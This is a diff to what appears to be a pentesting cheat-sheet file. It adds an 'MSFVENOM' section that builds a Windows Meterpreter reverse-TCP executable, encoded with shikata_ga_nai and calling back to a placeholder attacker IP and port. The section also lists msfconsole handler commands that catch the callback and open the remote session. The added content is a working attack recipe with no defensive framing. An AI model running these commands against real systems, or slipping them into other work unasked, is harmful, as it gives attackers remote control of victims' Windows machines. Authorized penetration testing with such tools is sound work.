@@ -525,7 +525,23 @@ Pentesting --> Web Application Analysis --> Web Vulnerability Scanners --> nikto
 `change (Change to a cmd)`
 
 
+**MSFVENOM **
+
+https://book.hacktricks.xyz/generic-methodologies-and-resources/shells/msfvenom
+
+`msfvenom -p windows/meterpreter/reverse_tcp --platform windows -a x86 -e x86/shikata_ga_nai -b "\x00" LHOST=[IP] LPORT=[XXXX] -f exe > Exploit.exe`
 
 
+`msfconsole`
+
+`use exploit/multi/handler`
+
+`set payload windows/meterpreter/reverse_tcp`
+
+`set LHOST [IP]`
+
+`exploit -j -z`
+
+`sessions -i 1`
 
 
